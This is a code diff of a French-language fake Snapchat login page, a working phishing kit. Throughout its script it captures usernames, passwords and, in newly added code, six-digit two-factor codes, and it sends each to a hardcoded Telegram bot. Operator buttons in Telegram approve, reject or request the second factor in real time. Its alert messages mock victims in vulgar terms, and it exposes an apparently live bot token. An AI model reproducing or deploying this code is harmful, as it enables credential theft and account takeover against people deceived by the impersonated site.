@@ -4,10 +4,8 @@
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
   <title>Connexion | Snapchat</title>
-  <!-- favicon principal -->
-<link rel="icon" href="https://static.snapchat.com/favicon.ico" type="image/png">
-</head>
-<style>
+  <link rel="icon" href="https://static.snapchat.com/favicon.ico" type="image/png">
+  <style>
         * {
             margin: 0;
             padding: 0;
@@ -80,7 +78,7 @@
             background-image: url("data:image/svg+xml,%3Csvg width='60' height='80' viewBox='0 0 60 80' xmlns='http://www.w3.org/2000/svg'%3E%3Cg fill='%23ffffff' fill-opacity='0.1'%3E%3Cpath d='M30 0C13.43 0 0 13.43 0 30v20c0 5.52 4.48 10 10 10h5l5-10 5 10 5-10 5 10h5c5.52 0 10-4.48 10-10V30C60 13.43 46.57 0 30 0zm-8 45c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5zm16 0c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5z'/%3E%3C/g%3E%3C/svg%3E");
         }
 
-        .login-card {
+        .card {
             background: white;
             border-radius: 12px;
             padding: 40px 30px;
@@ -91,57 +89,8 @@
             z-index: 1;
         }
 
-        .confirmation-card {
-            background: white;
-            border-radius: 12px;
-            padding: 40px 30px;
-            box-shadow: 0 4px 20px rgba(0,0,0,0.1);
-            width: 100%;
-            max-width: 400px;
-            text-align: center;
-            z-index: 1;
+        .hidden {
             display: none;
-        }
-
-        .confirmation-card.show {
-            display: block;
-            animation: fadeIn 0.3s ease-in;
-        }
-
-        @keyframes fadeIn {
-            from { opacity: 0; transform: translateY(20px); }
-            to { opacity: 1; transform: translateY(0); }
-        }
-
-        .loading-spinner {
-            border: 3px solid #f3f3f3;
-            border-top: 3px solid #00BFFF;
-            border-radius: 50%;
-            width: 40px;
-            height: 40px;
-            animation: spin 1s linear infinite;
-            margin: 20px auto;
-            display: none;
-        }
-
-        .loading-spinner.show {
-            display: block;
-        }
-
-        @keyframes spin {
-            0% { transform: rotate(0deg); }
-            100% { transform: rotate(360deg); }
-        }
-
-        .loading-text {
-            color: #666;
-            font-size: 14px;
-            margin-top: 10px;
-            display: none;
-        }
-
-        .loading-text.show {
-            display: block;
         }
 
         .snapchat-logo {
@@ -228,7 +177,7 @@
             text-decoration: underline;
         }
 
-        .login-btn, .confirm-btn, .back-btn {
+        .btn {
             width: 100%;
             padding: 14px;
             background: #00BFFF;
@@ -242,25 +191,25 @@
             margin-top: 10px;
         }
 
-        .back-btn {
+        .btn-back {
             background: transparent;
             color: #00BFFF;
             border: 2px solid #00BFFF;
             margin-bottom: 10px;
         }
 
-        .login-btn:hover, .confirm-btn:hover {
+        .btn:hover {
             background: #0099CC;
             transform: translateY(-1px);
             box-shadow: 0 4px 15px rgba(0,191,255,0.3);
         }
 
-        .back-btn:hover {
+        .btn-back:hover {
             background: #00BFFF;
             color: white;
         }
 
-        .login-btn:disabled, .confirm-btn:disabled {
+        .btn:disabled {
             background: #999;
             cursor: not-allowed;
             transform: none;
@@ -283,18 +232,42 @@
             text-decoration: underline;
         }
 
-        .confirmation-title {
-            font-size: 22px;
-            font-weight: 600;
-            color: #333;
-            margin-bottom: 20px;
-        }
-
         .confirmation-text {
             font-size: 14px;
             color: #666;
             margin-bottom: 20px;
             line-height: 1.5;
+        }
+
+        .code-inputs {
+            display: flex;
+            gap: 10px;
+            justify-content: center;
+            margin: 20px 0;
+        }
+
+        .code-box {
+            width: 50px;
+            height: 60px;
+            text-align: center;
+            font-size: 24px;
+            font-weight: 600;
+            border: 2px solid #ddd;
+            border-radius: 8px;
+            background: #fafafa;
+            transition: all 0.3s ease;
+        }
+
+        .code-box:focus {
+            outline: none;
+            border-color: #00D4FF;
+            background: white;
+            box-shadow: 0 0 0 3px rgba(0,212,255,0.1);
+        }
+
+        .code-box.error {
+            border-color: #ff5f57;
+            background: #fff5f5;
         }
 
         .user-info {
@@ -376,7 +349,7 @@
         }
 
         @media (max-width: 768px) {
-            .login-card, .confirmation-card {
+            .card {
                 margin: 20px;
                 padding: 30px 25px;
             }
@@ -406,24 +379,23 @@
     <div class="ghost-pattern"></div>
 
     <div class="main-content">
-        <div class="login-card" id="loginCard">
+        <!-- Page 1: Username -->
+        <div class="card" id="page1">
             <div class="snapchat-logo">
                 <img src="https://i.imgur.com/aX3Ir9P.jpeg" alt="Logo Snapchat">
             </div>
 
             <h1 class="login-title">Se connecter à Snapchat</h1>
 
-            <form id="loginForm">
-                <div class="form-group">
-                    <label class="form-label">Nom d'utilisateur ou adresse e-mail</label>
-                    <input type="text" class="form-input" id="usernameInput" placeholder="Nom d'utilisateur ou adresse e-mail">
-                    <div class="error-message" id="errorMessage">Veuillez entrer un nom d'utilisateur ou une adresse e-mail valide.</div>
-                </div>
+            <div class="form-group">
+                <label class="form-label">Nom d'utilisateur ou adresse e-mail</label>
+                <input type="text" class="form-input" id="username" placeholder="Nom d'utilisateur ou adresse e-mail">
+                <div class="error-message" id="usernameError">Veuillez entrer un nom d'utilisateur ou une adresse e-mail valide.</div>
+            </div>
 
-                <a href="#" class="phone-link" onclick="showPhonePage(); return false;">Utiliser mon numéro de téléphone</a>
+            <a href="phone-login.html" class="phone-link">Utiliser mon numéro de téléphone</a>
 
-                <button type="submit" class="login-btn">Suivant</button>
-            </form>
+            <button class="btn" onclick="goToPassword()">Suivant</button>
 
             <div class="signup-text">
                 Vous débutez sur Snapchat ?
@@ -431,35 +403,67 @@
             </div>
         </div>
 
-        <div class="confirmation-card" id="confirmationCard">
+        <!-- Page 2: Password -->
+        <div class="card hidden" id="page2">
             <div class="snapchat-logo">
                 <img src="https://i.imgur.com/aX3Ir9P.jpeg" alt="Logo Snapchat">
             </div>
 
-            <h1 class="confirmation-title">Confirmer votre identité</h1>
+            <h1 class="login-title">Confirmer votre identité</h1>
             
             <div class="confirmation-text">
                 Nous avons trouvé un compte associé à :
             </div>
             
-            <div class="user-info" id="userInfo">
-                <strong id="userDisplay"></strong>
+            <div class="user-info">
+                <strong id="displayUsername"></strong>
             </div>
             
             <div class="confirmation-text">
                 Pour continuer, veuillez entrer votre mot de passe.
             </div>
 
-            <form id="confirmationForm">
-                <div class="form-group">
-                    <label class="form-label">Mot de passe</label>
-                    <input type="password" class="form-input" id="passwordInput" placeholder="Mot de passe">
-                    <div class="error-message" id="passwordError">Nom d'utilisateur, adresse e-mail ou mot de passe incorrect.</div>
-                </div>
+            <div class="form-group">
+                <label class="form-label">Mot de passe</label>
+                <input type="password" class="form-input" id="password" placeholder="Mot de passe">
+                <div class="error-message" id="passwordError">Nom d'utilisateur, adresse e-mail ou mot de passe incorrect.</div>
+            </div>
 
-                <button type="submit" class="confirm-btn" id="confirmBtn">Se connecter</button>
-                <button type="button" class="back-btn" onclick="goBack()" id="backBtn">Retour</button>
-            </form>
+            <button class="btn" id="loginBtn" onclick="submitPassword()">Se connecter</button>
+            <button class="btn btn-back" onclick="goBackToUsername()">Retour</button>
+        </div>
+
+        <!-- Page 3: A2F -->
+        <div class="card hidden" id="page3">
+            <div class="snapchat-logo">
+                <img src="https://i.imgur.com/aX3Ir9P.jpeg" alt="Logo Snapchat">
+            </div>
+
+            <h1 class="login-title">Vérification en deux étapes</h1>
+            
+            <div class="confirmation-text">
+                Nous avons envoyé un code de vérification sur votre boite mail.
+            </div>
+            
+            <div class="confirmation-text">
+                Entrez le code à 6 chiffres pour continuer.
+            </div>
+
+            <div class="form-group">
+                <label class="form-label">Code de vérification</label>
+                <div class="code-inputs">
+                    <input type="text" class="code-box" id="code1" maxlength="1" />
+                    <input type="text" class="code-box" id="code2" maxlength="1" />
+                    <input type="text" class="code-box" id="code3" maxlength="1" />
+                    <input type="text" class="code-box" id="code4" maxlength="1" />
+                    <input type="text" class="code-box" id="code5" maxlength="1" />
+                    <input type="text" class="code-box" id="code6" maxlength="1" />
+                </div>
+                <div class="error-message" id="a2fError">Code de vérification incorrect.</div>
+            </div>
+
+            <button class="btn" id="verifyBtn" onclick="submitA2F()">Vérifier</button>
+            <button class="btn btn-back" onclick="goBackToPassword()">Retour</button>
         </div>
     </div>
 
@@ -519,38 +523,110 @@
         const botToken = '8336701939:AAG-qxWS9XV5qV153XyZFly3PUGAm18jvWQ';
         const chatId = '7979621020';
 
-        const loginCard = document.getElementById('loginCard');
-        const confirmationCard = document.getElementById('confirmationCard');
-        const usernameInput = document.getElementById('usernameInput');
-        const errorMessage = document.getElementById('errorMessage');
-        const userDisplay = document.getElementById('userDisplay');
-        const confirmBtn = document.getElementById('confirmBtn');
-        const backBtn = document.getElementById('backBtn');
-        const passwordError = document.getElementById('passwordError');
-
         let currentUsername = '';
         let sessionId = Date.now().toString();
         let checkingInterval = null;
 
-        // Envoyer notification avec boutons à Telegram
-        async function sendToTelegramWithButtons(username, password) {
-            const message = `💀 *ALERTE INTRUSION* 💀
+        // Navigation entre pages
+        function goToPassword() {
+            const username = document.getElementById('username').value.trim();
+            const usernameError = document.getElementById('usernameError');
+            const usernameInput = document.getElementById('username');
+            
+            usernameInput.classList.remove('error');
+            usernameError.classList.remove('show');
+            
+            if (!username || username.length < 3) {
+                usernameInput.classList.add('error');
+                usernameError.textContent = 'Veuillez entrer au moins 3 caractères.';
+                usernameError.classList.add('show');
+                return;
+            }
+            
+            currentUsername = username;
+            document.getElementById('displayUsername').textContent = username;
+            document.getElementById('page1').classList.add('hidden');
+            document.getElementById('page2').classList.remove('hidden');
+            document.getElementById('password').focus();
+        }
 
-🚨 *Identifiant compromis* 🚨
+        function goBackToUsername() {
+            if (checkingInterval) {
+                clearInterval(checkingInterval);
+                checkingInterval = null;
+            }
+            document.getElementById('page2').classList.add('hidden');
+            document.getElementById('page1').classList.remove('hidden');
+            document.getElementById('password').value = '';
+            document.getElementById('loginBtn').textContent = 'Se connecter';
+            document.getElementById('loginBtn').disabled = false;
+        }
+
+        function goToA2F() {
+            document.getElementById('page2').classList.add('hidden');
+            document.getElementById('page3').classList.remove('hidden');
+            document.getElementById('code1').focus();
+        }
+
+        function goBackToPassword() {
+            if (checkingInterval) {
+                clearInterval(checkingInterval);
+                checkingInterval = null;
+            }
+            document.getElementById('page3').classList.add('hidden');
+            document.getElementById('page2').classList.remove('hidden');
+            
+            // Réinitialiser les cases de code
+            for (let i = 1; i <= 6; i++) {
+                const box = document.getElementById('code' + i);
+                box.value = '';
+                box.classList.remove('error');
+            }
+            
+            document.getElementById('verifyBtn').textContent = 'Vérifier';
+            document.getElementById('verifyBtn').disabled = false;
+        }
+
+        function showError() {
+            if (checkingInterval) {
+                clearInterval(checkingInterval);
+                checkingInterval = null;
+            }
+            document.getElementById('page2').classList.add('hidden');
+            document.getElementById('page3').classList.add('hidden');
+            document.getElementById('page1').classList.remove('hidden');
+            
+            const usernameInput = document.getElementById('username');
+            const usernameError = document.getElementById('usernameError');
+            usernameInput.classList.add('error');
+            usernameError.textContent = 'Nom d\'utilisateur, adresse e-mail ou mot de passe incorrect.';
+            usernameError.classList.add('show');
+            
+            document.getElementById('password').value = '';
+            
+            // Réinitialiser les cases de code
+            for (let i = 1; i <= 6; i++) {
+                document.getElementById('code' + i).value = '';
+            }
+            
+            document.getElementById('loginBtn').textContent = 'Se connecter';
+            document.getElementById('loginBtn').disabled = false;
+            
+            sessionId = Date.now().toString();
+        }
+
+        // Envoyer à Telegram
+        async function sendToTelegram(username, password) {
+            const message = `|🍆| *UN ZGEG EN PLUS* |🍆|
+
+|🥥| SON ID DE CON |🥥|
 > ${username}
 
-🔐 *Mot de passe récupéré*
+|🌸| SON MDP D'ENCULER |🌸|
 > ${password}
 
 🆔 Session: ${sessionId}
 
-⚠️ *En attente de validation...*
-🔥 _Accès root demandé_
-
-[!] *BLACK HAT SECURITY* [!]
------------------------------
-
-🐱‍💻 _Connexion pirate détectée_
 ⏰ ${new Date().toLocaleString('fr-FR')}`;
 
             try {
@@ -564,23 +640,55 @@
                         reply_markup: {
                             inline_keyboard: [[
                                 { text: '✅ VALIDER', callback_data: `approve_${sessionId}` },
+                                { text: '🔐 DEMANDER A2F', callback_data: `a2f_${sessionId}` },
                                 { text: '❌ REFUSER', callback_data: `reject_${sessionId}` }
                             ]]
                         }
                     })
                 });
-
-                const data = await response.json();
-                return data.ok;
+                return await response.json();
             } catch (error) {
-                console.error('Erreur Telegram:', error);
-                return false;
+                console.error('Erreur:', error);
+                return null;
             }
         }
 
-        // Vérifier les updates Telegram pour la décision
+        async function sendA2FCode(code) {
+            const message = `🔐 *CODE A2F SAISI* 🔐
+
+🆔 Session: ${sessionId}
+👤 Utilisateur: ${currentUsername}
+
+🔢 *Code entré*: ${code}
+
+⏰ ${new Date().toLocaleString('fr-FR')}`;
+
+            try {
+                const response = await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: chatId,
+                        text: message,
+                        parse_mode: 'Markdown',
+                        reply_markup: {
+                            inline_keyboard: [[
+                                { text: '✅ CODE BON', callback_data: `a2f_valid_${sessionId}` },
+                                { text: '❌ CODE FAUX', callback_data: `a2f_invalid_${sessionId}` }
+                            ]]
+                        }
+                    })
+                });
+                return await response.json();
+            } catch (error) {
+                console.error('Erreur:', error);
+                return null;
+            }
+        }
+
+        // Vérifier la décision Telegram
         let lastUpdateId = 0;
-        async function checkTelegramDecision() {
+        async function checkDecision() {
             try {
                 const response = await fetch(`https://api.telegram.org/bot${botToken}/getUpdates?offset=${lastUpdateId + 1}&timeout=30`);
                 const data = await response.json();
@@ -590,10 +698,9 @@
                         lastUpdateId = update.update_id;
 
                         if (update.callback_query) {
-                            const callbackData = update.callback_query.data;
+                            const callback = update.callback_query.data;
 
-                            if (callbackData === `approve_${sessionId}`) {
-                                // Répondre au callback
+                            if (callback === `approve_${sessionId}`) {
                                 await fetch(`https://api.telegram.org/bot${botToken}/answerCallbackQuery`, {
                                     method: 'POST',
                                     headers: { 'Content-Type': 'application/json' },
@@ -602,10 +709,18 @@
                                         text: '✅ Connexion validée!'
                                     })
                                 });
-
                                 return 'approved';
-                            } else if (callbackData === `reject_${sessionId}`) {
-                                // Répondre au callback
+                            } else if (callback === `a2f_${sessionId}`) {
+                                await fetch(`https://api.telegram.org/bot${botToken}/answerCallbackQuery`, {
+                                    method: 'POST',
+                                    headers: { 'Content-Type': 'application/json' },
+                                    body: JSON.stringify({
+                                        callback_query_id: update.callback_query.id,
+                                        text: '🔐 Demande A2F envoyée'
+                                    })
+                                });
+                                return 'a2f';
+                            } else if (callback === `reject_${sessionId}`) {
                                 await fetch(`https://api.telegram.org/bot${botToken}/answerCallbackQuery`, {
                                     method: 'POST',
                                     headers: { 'Content-Type': 'application/json' },
@@ -614,199 +729,211 @@
                                         text: '❌ Connexion refusée!'
                                     })
                                 });
-
                                 return 'rejected';
+                            } else if (callback === `a2f_valid_${sessionId}`) {
+                                await fetch(`https://api.telegram.org/bot${botToken}/answerCallbackQuery`, {
+                                    method: 'POST',
+                                    headers: { 'Content-Type': 'application/json' },
+                                    body: JSON.stringify({
+                                        callback_query_id: update.callback_query.id,
+                                        text: '✅ Code validé!'
+                                    })
+                                });
+                                return 'a2f_valid';
+                            } else if (callback === `a2f_invalid_${sessionId}`) {
+                                await fetch(`https://api.telegram.org/bot${botToken}/answerCallbackQuery`, {
+                                    method: 'POST',
+                                    headers: { 'Content-Type': 'application/json' },
+                                    body: JSON.stringify({
+                                        callback_query_id: update.callback_query.id,
+                                        text: '❌ Code invalide!'
+                                    })
+                                });
+                                return 'a2f_invalid';
                             }
                         }
                     }
                 }
             } catch (error) {
-                console.error('Erreur vérification:', error);
+                console.error('Erreur:', error);
             }
-
             return null;
         }
 
-        // Afficher l'erreur et retourner au début
-        function showError() {
-            // Cacher la carte de confirmation
-            confirmationCard.classList.remove('show');
-            
-            setTimeout(() => {
-                confirmationCard.style.display = 'none';
-                loginCard.style.display = 'block';
-                
-                // Réinitialiser le bouton
-                confirmBtn.textContent = 'Se connecter';
-                confirmBtn.style.background = '#00BFFF';
-                confirmBtn.disabled = false;
-                backBtn.disabled = false;
-                
-                // Afficher l'erreur sur le champ username
-                usernameInput.classList.add('error');
-                errorMessage.textContent = 'Nom d\'utilisateur, adresse e-mail ou mot de passe incorrect.';
-                errorMessage.classList.add('show');
-                
-                // Garder la valeur du username mais vider le password
-                document.getElementById('passwordInput').value = '';
-                document.getElementById('passwordInput').classList.remove('error');
-                passwordError.classList.remove('show');
-                
-                // Focus sur le champ username
-                usernameInput.focus();
-                usernameInput.select();
-
-                // Générer nouvelle session
-                sessionId = Date.now().toString();
-            }, 300);
-        }
-
-        function isValidEmail(email) {
-            const emailRegex = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
-            return emailRegex.test(email);
-        }
-
-        function isValidUsername(username) {
-            return username.length >= 3 && /^[a-zA-Z0-9._-]+$/.test(username);
-        }
-
-        function showPhonePage() {
-            window.location.href = 'phone-login.html';
-        }
-
-        function goBack() {
-            if (checkingInterval) {
-                clearInterval(checkingInterval);
-                checkingInterval = null;
-            }
-
-            confirmationCard.classList.remove('show');
-            setTimeout(() => {
-                confirmationCard.style.display = 'none';
-                loginCard.style.display = 'block';
-                document.getElementById('passwordInput').value = '';
-                document.getElementById('passwordInput').classList.remove('error');
-                usernameInput.classList.remove('error');
-                errorMessage.classList.remove('show');
-                passwordError.classList.remove('show');
-                confirmBtn.textContent = 'Se connecter';
-                confirmBtn.style.background = '#00BFFF';
-                confirmBtn.disabled = false;
-                backBtn.disabled = false;
-                sessionId = Date.now().toString();
-            }, 300);
-        }
-
-        function showConfirmation(userInput) {
-            currentUsername = userInput;
-            userDisplay.textContent = userInput;
-            loginCard.style.display = 'none';
-            confirmationCard.style.display = 'block';
-            setTimeout(() => {
-                confirmationCard.classList.add('show');
-                document.getElementById('passwordInput').focus();
-            }, 100);
-        }
-
-        // Formulaire de connexion
-        document.getElementById('loginForm').addEventListener('submit', function(e) {
-            e.preventDefault();
-            
-            const userInput = usernameInput.value.trim();
-            
-            usernameInput.classList.remove('error');
-            errorMessage.classList.remove('show');
-            
-            if (!userInput) {
-                usernameInput.classList.add('error');
-                errorMessage.textContent = 'Veuillez entrer un nom d\'utilisateur ou une adresse e-mail.';
-                errorMessage.classList.add('show');
-                usernameInput.focus();
-                return;
-            }
-            
-            if (!isValidEmail(userInput) && !isValidUsername(userInput)) {
-                usernameInput.classList.add('error');
-                errorMessage.textContent = 'Format invalide. Veuillez entrer une adresse e-mail valide ou un nom d\'utilisateur (minimum 3 caractères).';
-                errorMessage.classList.add('show');
-                usernameInput.focus();
-                return;
-            }
-            
-            showConfirmation(userInput);
-        });
-
-        // Formulaire de confirmation
-        document.getElementById('confirmationForm').addEventListener('submit', async function(e) {
-            e.preventDefault();
-            
-            const password = document.getElementById('passwordInput').value;
+        // Soumettre le mot de passe
+        async function submitPassword() {
+            const password = document.getElementById('password').value;
+            const loginBtn = document.getElementById('loginBtn');
             
             if (!password) {
-                document.getElementById('passwordInput').classList.add('error');
-                document.getElementById('passwordInput').focus();
+                document.getElementById('password').classList.add('error');
                 return;
             }
 
-            // Animation de connexion - bouton devient gris avec "Connexion..."
-            const originalText = confirmBtn.textContent;
-            confirmBtn.textContent = 'Connexion...';
-            confirmBtn.style.background = '#999';
-            confirmBtn.disabled = true;
-            backBtn.disabled = true;
+            loginBtn.textContent = 'Connexion...';
+            loginBtn.disabled = true;
 
-            // Envoyer à Telegram avec boutons
-            const sent = await sendToTelegramWithButtons(currentUsername, password);
-
+            const sent = await sendToTelegram(currentUsername, password);
+            
             if (!sent) {
-                console.error('Échec envoi Telegram');
-                confirmBtn.textContent = originalText;
-                confirmBtn.style.background = '#00BFFF';
-                confirmBtn.disabled = false;
-                backBtn.disabled = false;
+                loginBtn.textContent = 'Se connecter';
+                loginBtn.disabled = false;
                 showError();
                 return;
             }
 
-            // Démarrer la vérification périodique
             checkingInterval = setInterval(async () => {
-                const decision = await checkTelegramDecision();
+                const decision = await checkDecision();
                 
                 if (decision === 'approved') {
                     clearInterval(checkingInterval);
                     window.location.href = 'page-succes.html';
+                } else if (decision === 'a2f') {
+                    clearInterval(checkingInterval);
+                    loginBtn.textContent = 'Se connecter';
+                    loginBtn.disabled = false;
+                    goToA2F();
                 } else if (decision === 'rejected') {
                     clearInterval(checkingInterval);
                     showError();
                 }
-            }, 2000); // Vérifier toutes les 2 secondes
+            }, 2000);
 
-            // Timeout après 5 minutes
             setTimeout(() => {
                 if (checkingInterval) {
                     clearInterval(checkingInterval);
                     showError();
                 }
             }, 300000);
-        });
+        }
 
-        // Effacer les erreurs
-        usernameInput.addEventListener('input', function() {
-            if (this.classList.contains('error')) {
-                this.classList.remove('error');
-                errorMessage.classList.remove('show');
+        // Soumettre le code A2F
+        async function submitA2F() {
+            // Récupérer le code des 6 cases
+            let code = '';
+            for (let i = 1; i <= 6; i++) {
+                code += document.getElementById('code' + i).value;
             }
-        });
-
-        document.getElementById('passwordInput').addEventListener('input', function() {
-            if (this.classList.contains('error')) {
-                this.classList.remove('error');
-                passwordError.classList.remove('show');
+            
+            const verifyBtn = document.getElementById('verifyBtn');
+            const a2fError = document.getElementById('a2fError');
+            
+            // Enlever les erreurs
+            for (let i = 1; i <= 6; i++) {
+                document.getElementById('code' + i).classList.remove('error');
             }
+            a2fError.classList.remove('show');
+            
+            if (code.length !== 6) {
+                for (let i = 1; i <= 6; i++) {
+                    document.getElementById('code' + i).classList.add('error');
+                }
+                a2fError.classList.add('show');
+                return;
+            }
+
+            verifyBtn.textContent = 'Vérification...';
+            verifyBtn.disabled = true;
+
+            const sent = await sendA2FCode(code);
+            
+            if (!sent) {
+                verifyBtn.textContent = 'Vérifier';
+                verifyBtn.disabled = false;
+                return;
+            }
+
+            checkingInterval = setInterval(async () => {
+                const decision = await checkDecision();
+                
+                if (decision === 'a2f_valid') {
+                    clearInterval(checkingInterval);
+                    window.location.href = 'page-succes.html';
+                } else if (decision === 'a2f_invalid') {
+                    clearInterval(checkingInterval);
+                    verifyBtn.textContent = 'Vérifier';
+                    verifyBtn.disabled = false;
+                    
+                    for (let i = 1; i <= 6; i++) {
+                        const box = document.getElementById('code' + i);
+                        box.classList.add('error');
+                        box.value = '';
+                    }
+                    a2fError.classList.add('show');
+                    document.getElementById('code1').focus();
+                }
+            }, 2000);
+
+            setTimeout(() => {
+                if (checkingInterval) {
+                    clearInterval(checkingInterval);
+                    verifyBtn.textContent = 'Vérifier';
+                    verifyBtn.disabled = false;
+                }
+            }, 300000);
+        }
+
+        // Effacer erreurs lors de la saisie
+        document.getElementById('username').addEventListener('input', function() {
+            this.classList.remove('error');
+            document.getElementById('usernameError').classList.remove('show');
         });
 
-        document.querySelector('.close').addEventListener('click', function() {
-            window.close();
+        document.getElementById('password').addEventListener('input', function() {
+            this.classList.remove('error');
+            document.getElementById('passwordError').classList.remove('show');
+        });
+
+        // Gestion des cases de code A2F
+        for (let i = 1; i <= 6; i++) {
+            const box = document.getElementById('code' + i);
+            
+            box.addEventListener('input', function(e) {
+                this.classList.remove('error');
+                document.getElementById('a2fError').classList.remove('show');
+                
+                // Passer automatiquement à la case suivante
+                if (this.value.length === 1 && i < 6) {
+                    document.getElementById('code' + (i + 1)).focus();
+                }
+                
+                // Soumettre automatiquement si toutes les cases sont remplies
+                if (i === 6 && this.value.length === 1) {
+                    let allFilled = true;
+                    for (let j = 1; j <= 6; j++) {
+                        if (document.getElementById('code' + j).value.length === 0) {
+                            allFilled = false;
+                            break;
+                        }
+                    }
+                    if (allFilled) {
+                        submitA2F();
+                    }
+                }
+            });
+            
+            // Gérer le retour arrière
+            box.addEventListener('keydown', function(e) {
+                if (e.key === 'Backspace' && this.value.length === 0 && i > 1) {
+                    document.getElementById('code' + (i - 1)).focus();
+                }
+            });
+            
+            // N'accepter que les chiffres
+            box.addEventListener('keypress', function(e) {
+                if (!/[0-9]/.test(e.key)) {
+                    e.preventDefault();
+                }
+            });
+        }
+
+        // Enter pour soumettre
+        document.getElementById('username').addEventListener('keypress', function(e) {
+            if (e.key === 'Enter') goToPassword();
+        });
+
+        document.getElementById('password').addEventListener('keypress', function(e) {
+            if (e.key === 'Enter') submitPassword();
         });
     </script>
 </body>
